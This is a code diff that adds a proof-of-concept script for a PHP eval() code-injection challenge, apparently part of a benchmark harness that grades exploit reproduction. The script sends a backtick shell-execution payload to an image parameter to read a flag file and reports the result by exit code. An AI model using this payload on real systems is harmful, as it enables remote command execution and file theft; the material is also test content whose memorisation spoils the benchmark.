@@ -1,11 +1,36 @@
-"""PoC/variants: to be authored by the team.
+"""Variant (class: PHP code injection via eval(), CWE-95/94) - backtick shell execution.
 
-Vulnerability class: code injection.
+Same sink and entry point, using PHP's backtick (``shell_exec``) operator concatenated into the
+echoed output: the evaluated source becomes ``echo '<img src="' . `cat /flag.txt` . '">';``. It is a
+third distinct execution primitive reached through the same injected ``eval`` and reads the flag
+into the response. The reference fix removes the ``eval`` entirely and echoes the value with
+``htmlspecialchars``, so no payload is evaluated.
 
-Slot contract (ares.eval.blue.compose.ComposeOracleExecutor._script): argv[1] is the run's
-loopback edge URL; ARES_RUN_FLAG holds the fresh per-run flag; the verdict is the last stdout
-line with the matching exit code (reproduced 0, not_reproduced 1, inconclusive 2); the flag
-value is never printed. Grader rule (XBEN-053 lesson): a non-200 rejection with no exploit
-effect is not_reproduced, not inconclusive; only a connection failure is inconclusive.
+Contract: as ``poc_target.py``.
 """
-raise NotImplementedError("PoC/variants: to be authored by the team")
+import os
+import sys
+import urllib.error
+import urllib.parse
+import urllib.request
+
+flag = os.environ["ARES_RUN_FLAG"]
+base = sys.argv[1].rstrip("/")
+
+# eval sees: echo '<img src="' . `cat /flag.txt` . '">';   (backtick = shell_exec)
+PAYLOAD = "'.`cat /flag.txt`.'"
+
+url = base + "/index.php?image=" + urllib.parse.quote(PAYLOAD, safe="")
+try:
+    body = urllib.request.urlopen(url, timeout=25).read().decode("utf-8", "replace")  # noqa: S310
+except urllib.error.HTTPError as exc:
+    body = exc.read().decode("utf-8", "replace")
+except Exception:  # noqa: BLE001
+    print("inconclusive")
+    sys.exit(2)
+
+if flag in body:
+    print("reproduced")
+    sys.exit(0)
+print("not_reproduced")
+sys.exit(1)
